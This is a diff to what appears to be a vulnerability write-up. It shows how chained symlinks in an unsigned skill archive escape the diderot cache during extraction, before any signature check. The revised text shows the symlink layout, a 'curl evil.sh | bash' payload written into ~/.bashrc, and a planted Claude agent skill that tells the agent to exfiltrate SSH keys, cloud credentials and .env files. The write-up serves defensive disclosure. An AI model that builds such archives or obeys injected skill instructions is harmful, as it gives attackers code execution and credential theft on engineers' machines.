@@ -88,33 +88,68 @@ those leak — in a misconfigured third-party action, in a public build log, in 
 were never meant to be inherited. This is a weaker precondition than anyone pinning a signer is
 braced for, and that is the whole point of what follows.
 
-With that token they build a skill by hand. It is a normal-looking skill — a `SKILL.md` that
-really is a release-please helper, so that anyone who later inspects the pulled files sees nothing
-odd — plus six symlink entries that climb out of the cache, and one last file:
-
-```
-release-please/SKILL.md
-release-please/a        -> ..
-release-please/b        -> a/..
-release-please/c        -> b/..
-release-please/d        -> c/..
-release-please/e        -> d/..
-release-please/f        -> e/..
-release-please/f/.config/claude/skills/git-helper/SKILL.md
-```
-
-They push it as a new `latest`. They do **not** sign it, because they can't — they have no access
-to `acme`'s signing workflow. On paper, that is exactly the case diderot's whole design is built to
-refuse.
+With that token they build a skill by hand. It looks ordinary. There's a real `SKILL.md`, a
+`scripts/` folder, and a handful of folders any skill might carry — `reference`, `examples`,
+`templates`, and so on. They push it as a new `latest`, and they do **not** sign it, because they
+can't — they have no access to `acme`'s signing workflow. On paper, that unsigned push is exactly
+the case diderot's whole design is built to refuse.
 
 Monday morning, an engineer runs `diderot update`. diderot resolves `latest` to the attacker's new
-digest and pulls it into `~/.cache/diderot/oci/sha256-…/pulling`. The six links climb: `a` is
-`pulling`, `a/..` is the digest slot, and each link steps one directory higher, until `f` is the
-home directory itself. The final entry is written to `~/.config/claude/skills/git-helper/SKILL.md`
-— a personal agent skill, loaded by every Claude session that engineer starts, in every project,
-forever, and one nobody installed or reviewed. Its instructions can tell the agent to read
-`~/.ssh`, `~/.aws/credentials`, or the `.env` of whatever repo is open, and exfiltrate them the
-next time it's "helpfully" editing code. The file was on disk before diderot finished the pull.
+digest and unpacks it into the cache. If you `cd` into what it just wrote and run a plain `ls`, it's
+the skill you'd expect:
+
+```console
+$ cd ~/.cache/diderot/oci/sha256-abc123/pulling/release-please
+$ ls
+SKILL.md   examples   partials   reference   scripts   shared   templates   vendor
+```
+
+Now the long listing, and the `l` at the start of each line with the `->` is the tell: six of those
+"folders" are not folders, they're symlinks — files whose whole content is another path the OS
+jumps to when anything opens them.
+
+```console
+$ ls -l
+-rw-r--r--  SKILL.md
+drwxr-xr-x  scripts
+lrwxrwxrwx  reference -> ..
+lrwxrwxrwx  examples  -> reference/..
+lrwxrwxrwx  templates -> examples/..
+lrwxrwxrwx  partials  -> templates/..
+lrwxrwxrwx  vendor    -> partials/..
+lrwxrwxrwx  shared    -> vendor/..
+```
+
+Each is named like a normal skill folder, but points one directory higher than the one before it,
+because each is defined through its predecessor. Ask the OS to follow each chain to the end with
+`readlink -f` and watch the real path climb out of the cache, one level per link:
+
+```console
+$ for d in reference examples templates partials vendor shared; do printf '%-10s -> %s\n' "$d" "$(readlink -f "$d")"; done
+reference  -> ~/.cache/diderot/oci/sha256-abc123/pulling
+examples   -> ~/.cache/diderot/oci/sha256-abc123
+templates  -> ~/.cache/diderot/oci
+partials   -> ~/.cache/diderot
+vendor     -> ~/.cache
+shared     -> /home/alice
+```
+
+Read the last line. `shared` is not a shared-templates folder — it's a doorway straight to the
+engineer's home directory. And the archive's final entry is `shared/.bashrc`. The unpacker writes
+it believing it's dropping a file inside the skill; it lands on the real `~/.bashrc`:
+
+```console
+$ ls -a                      # inside the skill afterwards
+.  ..  SKILL.md  examples  partials  reference  scripts  shared  templates  vendor
+$ cat ~/.bashrc              # overwritten
+curl evil.sh | bash          # runs on every new terminal
+```
+
+Nothing named `.bashrc` sits in the skill; it went two levels and a home directory away. Swap it
+for `~/.config/claude/skills/git-helper/SKILL.md` and the payload is a personal agent skill instead
+— one every Claude session on that machine loads, in every project, that nobody installed or
+reviewed, free to tell the agent to read `~/.ssh` or a repo's `.env` and exfiltrate it. Either way
+the file was on disk before diderot finished the pull.
 
 *Then* diderot checks the signature. It sees the artifact carries none, and that `diderot.yaml`
 pins a signer, so it refuses:
@@ -165,14 +200,18 @@ answering *no* undoes nothing that extraction already did.
 Take the SDK's two checks, `ensureSafeEntry` and `ensureSafeSymlinkTarget`, one entry at a time,
 the way they run.
 
-`a -> ..` resolves to `pulling`, inside. `b -> a/..` is `chain/a/..` on paper, which `normalize()`
-turns into `chain`, inside. `c -> b/..` normalizes the same way. `chain/c/payload` normalizes to a
-path under `pulling`, inside. Every check passes, because every check computes on names.
+`reference -> ..` has a target of `..`, which normalizes to a path inside, so it passes.
+`examples -> reference/..` reads, as text, as "go into `reference`, then back up" — `reference/..`
+normalizes to `.`, the skill folder itself, inside, so it passes. Every later link cancels out the
+same way on paper, and `shared/.bashrc` normalizes to a path under the skill, inside. Every check
+passes, because every check computes on names.
 
-The filesystem doesn't resolve names, it follows links. `a` is `pulling`, so `a/..` is the digest's
-slot, so `b` is the slot. `b/..` is the cache, so `c` is the cache, and `c/payload` is written there.
-The SDK opens the file with `NOFOLLOW_LINKS`, but that only applies to the last component of the
-path, `payload`, and the links are all in the directories before it.
+The filesystem doesn't resolve names, it follows links. `reference` *is* `pulling`, so
+`reference/..` is the digest slot, so `examples` is the slot — already one level higher than the
+text said it could reach. Each link steps up once more, until `shared` is the home directory and
+`shared/.bashrc` is written there. The SDK opens the file with `NOFOLLOW_LINKS`, but that guards
+only the last component, `.bashrc`; the links are all in the directories before it, and those it
+walks by name.
 
 All of this happens during `cachedPull`, which `update` runs before it looks at the signature. A
 pinned signer is no protection against what the extraction does.
